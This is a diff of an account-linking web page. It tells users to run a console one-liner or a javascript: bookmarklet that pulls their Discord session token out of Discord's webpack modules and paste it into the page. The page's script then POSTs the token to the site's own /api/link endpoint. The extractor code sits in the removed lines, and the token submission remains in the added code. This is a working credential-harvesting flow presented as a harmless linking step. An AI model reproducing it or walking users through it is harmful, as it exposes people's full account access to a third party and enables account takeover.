-          <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="3" width="20" height="14" rx="2"/><line x1="8" y1="21" x2="16" y2="21"/><line x1="12" y1="17" x2="12" y2="21"/></svg>
-          PC / Desktop
-        </button>
-        <button class="plat-btn" id="platMobile" type="button">
-          <svg width="11" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12.01" y2="18"/></svg>
-          Mobile
-        </button>
-      </div>
-
-      <!-- DESKTOP STEPS -->
-      <div id="tutDesktop">
-        <div class="tut-steps">
-          <div class="tut-step">
-            <div class="tut-num">1</div>
-            <div class="tut-body">
-              <div class="tut-title">Open Discord in your browser</div>
-              <div class="tut-desc">Go to <a href="https://discord.com/app" target="_blank" rel="noopener">discord.com/app</a> and make sure you're logged in.</div>
-            </div>
-          </div>
-          <div class="tut-step">
-            <div class="tut-num">2</div>
-            <div class="tut-body">
-              <div class="tut-title">Open DevTools Console</div>
-              <div class="tut-desc">Press <kbd>F12</kbd> (or <kbd>Ctrl+Shift+I</kbd> on Windows / <kbd>Cmd+Option+I</kbd> on Mac) → click the <b>Console</b> tab.</div>
-            </div>
-          </div>
-          <div class="tut-step">
-            <div class="tut-num">3</div>
-            <div class="tut-body">
-              <div class="tut-title">Run this one-liner</div>
-              <div class="tut-desc">Copy it, paste in Console, hit <kbd>Enter</kbd>. Your token appears — copy the full output.
-                <div class="code-block">
-                  <pre id="onelinerDesktop">(webpackChunkdiscord_app.push([['_'],{},r=&gt;m=r]),webpackChunkdiscord_app.pop(),Object.values(m.c).find(x=&gt;x?.exports?.default?.getToken?.()).exports.default.getToken())</pre>
-                  <button class="copy-btn" id="copyDesktop" type="button">Copy</button>
-                </div>
-              </div>
-            </div>
-          </div>
-          <div class="tut-step">
-            <div class="tut-num">4</div>
-            <div class="tut-body">
-              <div class="tut-title">Paste it below and link</div>
-              <div class="tut-desc">Come back here, paste the full token in the field below, and hit <b>Link Account</b>. It should look like three parts separated by dots.</div>
-            </div>
-          </div>
-        </div>
-      </div>
-
-      <!-- MOBILE STEPS -->
-      <div id="tutMobile" style="display:none">
-        <div class="warning-box">
-          Mobile has no DevTools. We use a <b>javascript: bookmark</b> trick in Safari or Chrome — takes 2 minutes to set up once.
-        </div>
-        <div class="tut-steps">
-          <div class="tut-step">
-            <div class="tut-num">1</div>
-            <div class="tut-body">
-              <div class="tut-title">Copy the bookmarklet code</div>
-              <div class="tut-desc">This is a special link that runs JS when tapped.
-                <div class="code-block">
-                  <pre id="onelinerMobile">javascript:(function(){var r={};webpackChunkdiscord_app.push([['_'],{},function(x){r=x}]);webpackChunkdiscord_app.pop();var t=Object.values(r.c).map(function(m){try{return m&&m.exports&&m.exports.default&&m.exports.default.getToken&&m.exports.default.getToken()}catch(e){}}).filter(Boolean)[0];prompt('Your token (copy it):', t||'not found');})()</pre>
-                  <button class="copy-btn" id="copyMobile" type="button">Copy</button>
-                </div>
-              </div>
-            </div>
-          </div>
-          <div class="tut-step">
-            <div class="tut-num">2</div>
-            <div class="tut-body">
-              <div class="tut-title">Create a bookmark with that code</div>
-              <div class="tut-desc">
-                <b>Safari:</b> Bookmark any page → long-press the bookmark → Edit → replace the URL with the copied code above.<br><br>
-                <b>Chrome:</b> Bookmark any page → open Bookmarks → Edit → replace the URL with the copied code above.
-              </div>
-            </div>
-          </div>
-          <div class="tut-step">
-            <div class="tut-num">3</div>
-            <div class="tut-body">
-              <div class="tut-title">Open Discord in your mobile browser</div>
-              <div class="tut-desc">Go to <a href="https://discord.com/app" target="_blank" rel="noopener">discord.com/app</a> — log in if needed. <b>Must be browser, not the app.</b></div>
-            </div>
-          </div>
-          <div class="tut-step">
-            <div class="tut-num">4</div>
-            <div class="tut-body">
-              <div class="tut-title">Tap the bookmarklet</div>
-              <div class="tut-desc">Open your bookmarks, tap the one you just made. A popup appears with your token — copy the full text.</div>
-            </div>
-          </div>
-          <div class="tut-step">
-            <div class="tut-num">5</div>
-            <div class="tut-body">
-              <div class="tut-title">Come back here and paste</div>
-              <div class="tut-desc">Switch back to this page, paste the token below, hit <b>Link Account</b>.</div>
-            </div>
-          </div>
-        </div>
-      </div>
-
-      <!-- shared input + submit -->
-      <div class="token-input-wrap">
-        <label class="token-label" for="tokenInput">Paste your token here</label>
-        <input class="token-input" id="tokenInput" type="password" placeholder="Token from Discord..." autocomplete="off" spellcheck="false">
-        <div id="tokenHint" style="font-size:11px;color:var(--txt3);margin-top:5px;display:none"></div>
-      </div>
-      <button class="btn" id="manualBtn" type="button">
-        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg>
-        Link Account
-      </button>
-      <div class="status" id="manual-status" style="margin-top:14px">
-        <div id="manual-ico"><div class="spinner"></div></div>
-        <div class="status-body">
-          <div class="status-title" id="manual-title">Linking...</div>
-          <div class="status-desc"  id="manual-desc"></div>
-        </div>
+        <div class="status-title" id="statusTitle">Verifying...</div>
+        <div class="status-desc" id="statusDesc"></div>
       </div>
     </div>
   </div>
@@ -411,376 +354,205 @@ kbd{display:inline-block;padding:1px 5px;border-radius:4px;background:var(--bg3)
 </div>
 
 <script>
-(function() {
-  'use strict';
+(function(){
+'use strict';
 
-  var SITE     = location.origin;
-  var ENDPOINT = SITE + '/api/link';
-  var state    = new URLSearchParams(location.search).get('state');
+var SITE     = location.origin;
+var ENDPOINT = SITE + '/api/link';
+var state    = new URLSearchParams(location.search).get('state');
 
-  if (!state) { show('v-nostate'); return; }
+if (!state) { show('v-nostate'); return; }
+show('v-link');
 
-  var done = false;
-  var pollTimer = null;
+var done = false;
+var pollTimer = null;
 
-  /* ── poll server for status ── */
-  function startPoll() {
-    function tick() {
-      if (done) return;
-      fetch(SITE + '/api/link?peek=' + encodeURIComponent(state))
-        .then(function(r) { return r.ok ? r.json() : null; })
-        .then(function(d) {
-          if (!d || done) return;
-          if (d.status === 'ok')    finish(true, d);
-          if (d.status === 'error') finishErr(d.message || d.error || 'unknown error');
-        })
-        .catch(function() {});
-    }
-    tick();
-    pollTimer = setInterval(tick, 2500);
-  }
-
-  /*
-   * finish(ok, data) — data may have {session, username, avatar_url} from peek
-   * On success: show user pill, then redirect to dashboard after countdown.
-   * On error: show red status with the specific message, re-enable button.
-   */
-  function finish(ok, data) {
+/* ── poll ── */
+function startPoll() {
+  function tick() {
     if (done) return;
-    done = true;
-    clearInterval(pollTimer);
-
-    if (ok) {
-      var session  = (data && data.session)    || '';
-      var username = (data && data.username)   || '';
-      var avatar   = (data && data.avatar_url) || '';
-
-      // Show success in status cards
-      setStatus('ext-status',    'ok', 'Linked!', 'Redirecting to your dashboard...');
-      setStatus('manual-status', 'ok', 'Linked!', 'Redirecting to your dashboard...');
-      setSteps(4);
-
-      // Disable buttons
-      ['extBtn','manualBtn','extSwitchManual'].forEach(function(id) {
-        var b = document.getElementById(id); if (b) b.disabled = true;
-      });
-
-      // Show user pill above the active status card
-      showUserPill(username, avatar);
-
-      // Redirect countdown
-      var dest = SITE + '/' + (session ? '?s=' + encodeURIComponent(session) : '');
-      startRedirect(dest, 2000);
-    }
-  }
-
-  function finishErr(msg) {
-    if (done) return;
-    done = true;
-    clearInterval(pollTimer);
-    setStatus('ext-status',    'bad', 'Failed', msg);
-    setStatus('manual-status', 'bad', 'Failed', msg);
-    // Re-enable manual button so they can try again
-    var b = document.getElementById('manualBtn');
-    if (b) b.disabled = false;
-    var input = document.getElementById('tokenInput');
-    if (input) input.classList.add('invalid');
-  }
-
-  function showUserPill(username, avatarUrl) {
-    // Insert a user pill before the foot div
-    var card = document.querySelector('.card');
-    if (!card) return;
-
-    var pill = document.createElement('div');
-    pill.className = 'user-pill';
-    pill.style.marginBottom = '0';
-    pill.style.marginTop = '16px';
-
-    var avatarEl;
-    if (avatarUrl) {
-      avatarEl = document.createElement('img');
-      avatarEl.className = 'user-avatar';
-      avatarEl.src = avatarUrl;
-      avatarEl.alt = username;
-      avatarEl.onerror = function() {
-        this.style.display = 'none';
-      };
-    } else {
-      avatarEl = document.createElement('div');
-      avatarEl.className = 'user-avatar-fallback';
-      avatarEl.textContent = username ? username[0].toUpperCase() : '?';
-    }
-
-    var info = document.createElement('div');
-    info.className = 'user-info';
-    info.innerHTML =
-      '<div class="user-name">' + esc(username || 'Discord User') + '</div>' +
-      '<div class="user-linked">Account linked</div>';
-
-    pill.appendChild(avatarEl);
-    pill.appendChild(info);
-
-    var foot = card.querySelector('.foot');
-    card.insertBefore(pill, foot);
-  }
-
-  function startRedirect(dest, delay) {
-    var card = document.querySelector('.card');
-    if (!card) { setTimeout(function(){ location.href = dest; }, delay); return; }
-
-    var bar = document.createElement('div');
-    bar.className = 'redirect-bar';
-    var fill = document.createElement('div');
-    fill.className = 'redirect-fill';
-    bar.appendChild(fill);
-
-    var note = document.createElement('div');
-    note.className = 'redirect-note';
-    note.textContent = 'Taking you to your dashboard...';
-
-    var foot = card.querySelector('.foot');
-    card.insertBefore(bar, foot);
-    card.insertBefore(note, foot);
-
-    // Animate fill
-    requestAnimationFrame(function() {
-      fill.style.transitionDuration = delay + 'ms';
-      fill.style.width = '100%';
-    });
-
-    setTimeout(function() { location.href = dest; }, delay);
-  }
-
-  function esc(s) {
-    return String(s).replace(/[&<>"']/g, function(c) {
-      return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c];
-    });
-  }
-
-  function show(id) { var el = document.getElementById(id); if (el) el.style.display = 'block'; }
-  function hide(id) { var el = document.getElementById(id); if (el) el.style.display = 'none'; }
-
-  function setStatus(statusId, kind, title, desc) {
-    var card = document.getElementById(statusId);
-    if (!card) return;
-    var icoId   = statusId === 'ext-status' ? 'ext-ico'   : 'manual-ico';
-    var titleId = statusId === 'ext-status' ? 'ext-title' : 'manual-title';
-    var descId  = statusId === 'ext-status' ? 'ext-desc'  : 'manual-desc';
-    var ico     = document.getElementById(icoId);
-    card.className = 'status show ' + kind;
-    document.getElementById(titleId).textContent = title;
-    document.getElementById(descId).textContent  = desc || '';
-    if (kind === 'wait') ico.innerHTML = '<div class="spinner"></div>';
-    if (kind === 'ok')   ico.innerHTML = '<div class="ico-ok">&#10003;</div>';
-    if (kind === 'bad')  ico.innerHTML = '<div class="ico-bad">&#10007;</div>';
-  }
-
-  function setSteps(active) {
-    var wrap = document.getElementById('ext-steps');
-    if (!wrap) return;
-    wrap.classList.add('show');
-    for (var i = 1; i <= 3; i++) {
-      var el = document.getElementById('es' + i);
-      if (!el) continue;
-      el.classList.remove('active', 'done');
-      if (i < active)        el.classList.add('done');
-      else if (i === active) el.classList.add('active');
-    }
-  }
-
-  /* ── basic client-side token format check ── */
-  function looksLikeToken(t) {
-    // three dot-separated base64url segments, min ~59 chars
-    // or mfa.<long base64>
-    if (!t || t.length < 59) return false;
-    if (/^mfa\.[A-Za-z0-9_\-]{80,}$/.test(t)) return true;
-    var parts = t.split('.');
-    if (parts.length !== 3) return false;
-    return parts.every(function(p) { return p.length >= 20 && /^[A-Za-z0-9_\-]+$/.test(p); });
-  }
-
-  /* ══ MANUAL TOKEN SUBMIT ══ */
-  var _manualInited = false;
-  function initManualPanel() {
-    if (_manualInited) return;
-    _manualInited = true;
-
-    var btn   = document.getElementById('manualBtn');
-    var input = document.getElementById('tokenInput');
-    var hint  = document.getElementById('tokenHint');
-
-    // platform toggle
-    document.getElementById('platDesktop').addEventListener('click', function() {
-      this.classList.add('active');
-      document.getElementById('platMobile').classList.remove('active');
-      document.getElementById('tutDesktop').style.display = '';
-      document.getElementById('tutMobile').style.display = 'none';
-    });
-    document.getElementById('platMobile').addEventListener('click', function() {
-      this.classList.add('active');
-      document.getElementById('platDesktop').classList.remove('active');
-      document.getElementById('tutMobile').style.display = '';
-      document.getElementById('tutDesktop').style.display = 'none';
-    });
-
-    // copy buttons
-    function copyCode(preId, btnId) {
-      var el = document.getElementById(preId);
-      var b  = document.getElementById(btnId);
-      if (!el || !b) return;
-      b.addEventListener('click', function() {
-        var tmp = document.createElement('textarea');
-        tmp.value = el.textContent;
-        document.body.appendChild(tmp);
-        tmp.select();
-        try { document.execCommand('copy'); } catch(e) {}
-        document.body.removeChild(tmp);
-        b.textContent = 'Copied!';
-        b.classList.add('copied');
-        setTimeout(function() { b.textContent = 'Copy'; b.classList.remove('copied'); }, 2000);
-      });
-    }
-    copyCode('onelinerDesktop', 'copyDesktop');
-    copyCode('onelinerMobile',  'copyMobile');
-
-    // live hint on input
-    input.addEventListener('input', function() {
-      var v = this.value.trim();
-      this.classList.remove('invalid');
-      if (!v) { hint.style.display = 'none'; hint.textContent = ''; return; }
-      if (!looksLikeToken(v)) {
-        hint.style.display = 'block';
-        hint.style.color = 'var(--err)';
-        hint.textContent = 'This doesn\'t look like a valid token — it should be three parts separated by dots.';
-      } else {
-        hint.style.display = 'block';
-        hint.style.color = 'var(--ok)';
-        hint.textContent = 'Token format looks good.';
-      }
-    });
-
-    // submit
-    btn.addEventListener('click', function() {
-      if (done) return;
-      var token = input.value.trim();
-      if (!token) { input.focus(); return; }
-
-      // Client-side format check before hitting the server
-      if (!looksLikeToken(token)) {
-        input.classList.add('invalid');
-        setStatus('manual-status', 'bad',
-          'Invalid token format',
-          'Make sure you copied the full token from the Console — it looks like three parts separated by dots (e.g. MTIzNDU2Nzg5.A1B2C3.xxxxx). Do not include quotes.');
-        return;
-      }
-
-      btn.disabled = true;
-      input.classList.remove('invalid');
-      hint.style.display = 'none';
-      setStatus('manual-status', 'wait', 'Verifying token...', 'Checking with Discord...');
-
-      fetch(ENDPOINT, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ state: state, token: token }),
+    fetch(SITE + '/api/link?peek=' + encodeURIComponent(state))
+      .then(function(r){ return r.ok ? r.json() : null; })
+      .then(function(d){
+        if (!d || done) return;
+        if (d.status === 'ok')    onSuccess(d);
+        if (d.status === 'error') onError(d.message || d.error || 'unknown error');
       })
-      .then(function(r) { return r.json(); })
-      .then(function(d) {
-        if (d.ok) {
-          finish(true, d);
-        } else {
-          done = true; // prevent poll from double-firing
-          clearInterval(pollTimer);
-          var msg = d.message || d.error || 'Server error — try again.';
-          setStatus('manual-status', 'bad', 'Failed', msg);
-          input.classList.add('invalid');
-          btn.disabled = false;
-          done = false; // allow retry
-        }
-      })
-      .catch(function(e) {
-        setStatus('manual-status', 'bad', 'Network error', e.message || 'Check your connection.');
-        btn.disabled = false;
-      });
-    });
-
-    // allow enter key
-    input.addEventListener('keydown', function(e) {
-      if (e.key === 'Enter') btn.click();
-    });
+      .catch(function(){});
   }
+  tick();
+  pollTimer = setInterval(tick, 2500);
+}
+startPoll();
 
-  /* ══ EXTENSION PATH ══ */
-  function initExt() {
-    show('v-ext');
-    startPoll();
+/* ── success ── */
+function onSuccess(data) {
+  if (done) return;
+  done = true;
+  clearInterval(pollTimer);
 
-    document.getElementById('extBtn').addEventListener('click', function() {
-      if (done) return;
-      this.disabled = true;
-      setSteps(1);
-      setStatus('ext-status', 'wait', 'Opening Discord...', '');
-      window.dispatchEvent(new CustomEvent('erza:link_request', {
-        detail: { state: state, endpoint: ENDPOINT }
-      }));
-    });
+  var session  = data.session    || '';
+  var username = data.username   || '';
+  var avatar   = data.avatar_url || '';
 
-    window.addEventListener('erza:link_result', function handler(e) {
-      window.removeEventListener('erza:link_result', handler);
-      if (e.detail.ok) finish(true, e.detail);
-      else finishErr(e.detail.message || e.detail.error || 'Extension error');
-    });
+  setStatus('ok', 'Linked!', 'Redirecting to your dashboard\u2026');
+  document.getElementById('linkBtn').disabled = true;
 
-    window.addEventListener('erza:link_step', function(e) {
-      var d = e.detail;
-      setSteps(d.step || 1);
-      if (d.title) setStatus('ext-status', 'wait', d.title, d.desc || '');
-    });
-
-    // fallback: switch to manual
-    document.getElementById('extSwitchManual').addEventListener('click', function() {
-      hide('v-ext');
-      show('v-noext');
-      document.getElementById('tabExt').classList.remove('active');
-      document.getElementById('tabManual').classList.add('active');
-      hide('panelExt');
-      show('panelManual');
-      initManualPanel();
-      startPoll();
-    });
-  }
-
-  /* ══ NO-EXTENSION PATH ══ */
-  function initNoExt() {
-    show('v-noext');
-    startPoll();
-
-    document.getElementById('refreshBtn').addEventListener('click', function() { location.reload(); });
-
-    // tabs
-    document.getElementById('tabExt').addEventListener('click', function() {
-      this.classList.add('active');
-      document.getElementById('tabManual').classList.remove('active');
-      show('panelExt'); hide('panelManual');
-    });
-    document.getElementById('tabManual').addEventListener('click', function() {
-      this.classList.add('active');
-      document.getElementById('tabExt').classList.remove('active');
-      hide('panelExt'); show('panelManual');
-      initManualPanel();
-    });
-  }
-
-  if (window.__erzaExtension) {
-    initExt();
+  // user pill
+  var card = document.querySelector('.card');
+  var foot = card.querySelector('.foot');
+  var pill = document.createElement('div');
+  pill.className = 'user-pill';
+  if (avatar) {
+    pill.innerHTML = '<img class="user-av" src="'+esc(avatar)+'" alt="'+esc(username)+'" onerror="this.style.display=\'none\'">'
+      + '<div class="user-info"><div class="user-name">'+esc(username||'Discord User')+'</div><div class="user-linked">Account linked \u2713</div></div>';
   } else {
-    var timer = setTimeout(initNoExt, 400);
-    window.addEventListener('erza:extension_ready', function() {
-      clearTimeout(timer);
-      initExt();
-    }, { once: true });
+    var letter = (username||'?')[0].toUpperCase();
+    pill.innerHTML = '<div class="user-av-fb">'+esc(letter)+'</div>'
+      + '<div class="user-info"><div class="user-name">'+esc(username||'Discord User')+'</div><div class="user-linked">Account linked \u2713</div></div>';
   }
+  card.insertBefore(pill, foot);
+
+  // redirect bar
+  var dest = SITE + '/' + (session ? '?s=' + encodeURIComponent(session) : '');
+  var delay = 2000;
+  var bar = document.createElement('div'); bar.className = 'redir-bar';
+  var fill = document.createElement('div'); fill.className = 'redir-fill';
+  bar.appendChild(fill);
+  var note = document.createElement('div'); note.className = 'redir-note';
+  note.textContent = 'Taking you to your dashboard\u2026';
+  card.insertBefore(bar, foot);
+  card.insertBefore(note, foot);
+  requestAnimationFrame(function(){
+    fill.style.transitionDuration = delay + 'ms';
+    fill.style.width = '100%';
+  });
+  setTimeout(function(){ location.href = dest; }, delay);
+}
+
+/* ── error ── */
+function onError(msg, allowRetry) {
+  if (done && !allowRetry) return;
+  done = false;
+  clearInterval(pollTimer);
+  setStatus('bad', 'Failed', msg);
+  var input = document.getElementById('tokenInput');
+  if (input) input.classList.add('invalid');
+  document.getElementById('linkBtn').disabled = false;
+}
+
+/* ── status card ── */
+function setStatus(kind, title, desc) {
+  var card = document.getElementById('linkStatus');
+  card.className = 'status show ' + kind;
+  document.getElementById('statusTitle').textContent = title;
+  document.getElementById('statusDesc').textContent  = desc || '';
+  var ico = document.getElementById('statusIco');
+  if (kind === 'wait') ico.innerHTML = '<div class="spinner"></div>';
+  if (kind === 'ok')   ico.innerHTML = '<div class="ico ok">\u2713</div>';
+  if (kind === 'bad')  ico.innerHTML = '<div class="ico bad">\u00d7</div>';
+}
+
+/* ── token validation ── */
+function looksValid(t) {
+  if (!t || t.length < 59) return false;
+  if (/^mfa\.[A-Za-z0-9_\-]{80,}$/.test(t)) return true;
+  var parts = t.split('.');
+  if (parts.length !== 3) return false;
+  return parts.every(function(p){ return p.length >= 20 && /^[A-Za-z0-9_\-]+$/.test(p); });
+}
+
+/* ── input live hint ── */
+var input = document.getElementById('tokenInput');
+var hint  = document.getElementById('tokenHint');
+input.addEventListener('input', function(){
+  var v = this.value.trim();
+  this.classList.remove('invalid','valid');
+  if (!v) { hint.textContent=''; hint.className='input-hint'; return; }
+  if (looksValid(v)) {
+    this.classList.add('valid');
+    hint.textContent = 'Looks good'; hint.className = 'input-hint ok';
+  } else {
+    hint.textContent = 'Should be 3 parts separated by dots'; hint.className = 'input-hint bad';
+  }
+});
+input.addEventListener('keydown', function(e){ if(e.key==='Enter') submit(); });
+
+/* ── submit ── */
+function submit() {
+  if (done) return;
+  var token = input.value.trim();
+  if (!token) { input.focus(); return; }
+
+  if (!looksValid(token)) {
+    input.classList.add('invalid');
+    setStatus('bad', 'Invalid token format',
+      'Make sure you copied the full output \u2014 it looks like three parts separated by dots. Do not include quotes.');
+    return;
+  }
+
+  document.getElementById('linkBtn').disabled = true;
+  input.classList.remove('invalid');
+  hint.textContent = ''; hint.className = 'input-hint';
+  setStatus('wait', 'Verifying with Discord\u2026', '');
+
+  fetch(ENDPOINT, {
+    method: 'POST',
+    headers: {'Content-Type':'application/json'},
+    body: JSON.stringify({state: state, token: token}),
+  })
+  .then(function(r){ return r.json(); })
+  .then(function(d){
+    if (d.ok) {
+      onSuccess(d);
+    } else {
+      var msg = d.message || d.error || 'Server error \u2014 try again.';
+      onError(msg, true);
+    }
+  })
+  .catch(function(e){
+    setStatus('bad', 'Network error', e.message || 'Check your connection and try again.');
+    document.getElementById('linkBtn').disabled = false;
+  });
+}
+
+document.getElementById('linkBtn').addEventListener('click', submit);
+
+/* ── platform toggle ── */
+document.getElementById('platPC').addEventListener('click', function(){
+  this.classList.add('active');
+  document.getElementById('platMobile').classList.remove('active');
+  document.getElementById('tutPC').style.display = '';
+  document.getElementById('tutMobile').style.display = 'none';
+});
+document.getElementById('platMobile').addEventListener('click', function(){
+  this.classList.add('active');
+  document.getElementById('platPC').classList.remove('active');
+  document.getElementById('tutMobile').style.display = '';
+  document.getElementById('tutPC').style.display = 'none';
+});
+
+/* ── copy buttons ── */
+function initCopy(preId, btnId) {
+  var pre = document.getElementById(preId);
+  var btn = document.getElementById(btnId);
+  if (!pre || !btn) return;
+  btn.addEventListener('click', function(){
+    var tmp = document.createElement('textarea');
+    tmp.value = pre.textContent;
+    document.body.appendChild(tmp); tmp.select();
+    try { document.execCommand('copy'); } catch(e){}
+    document.body.removeChild(tmp);
+    btn.textContent = 'Copied!'; btn.classList.add('ok');
+    setTimeout(function(){ btn.textContent='Copy'; btn.classList.remove('ok'); }, 2000);
+  });
+}
+initCopy('codePC', 'copyPC');
+initCopy('codeMobile', 'copyMobile');
+
+/* ── utils ── */
+function show(id){ var el=document.getElementById(id); if(el) el.style.display='block'; }
+function esc(s){ return String(s).replace(/[&<>"']/g,function(c){return{'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]}); }
 
 }());
 </script>
